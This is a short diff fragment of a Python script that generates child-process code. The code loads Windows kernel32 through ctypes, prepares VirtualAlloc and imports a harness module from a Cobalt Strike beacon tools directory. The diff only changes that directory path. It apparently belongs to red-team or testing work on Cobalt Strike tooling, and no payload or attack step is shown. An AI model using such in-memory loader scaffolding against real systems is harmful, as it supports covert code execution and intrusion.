@@ -64,7 +64,7 @@ child_src = (
     "import ctypes, struct, sys, time, os\n"
     "from ctypes import wintypes\n"
     "CTRL = sys.argv[1]; OUT = sys.argv[2]\n"
-    "sys.path.insert(0, r'C:\\Users\\Administrator\\Desktop\\cobaltstrike\\cobaltstrike\\beacon\\tools')\n"
+    "sys.path.insert(0, r'C:\\Users\\Administrator\\Desktop\\cobaltstrike\\cobaltstrike-ours\\beacon\\tools')\n"
     "import kit_bg_harness as B\n"
     "k32 = ctypes.windll.kernel32\n"
     "k32.VirtualAlloc.restype = ctypes.c_void_p\n"
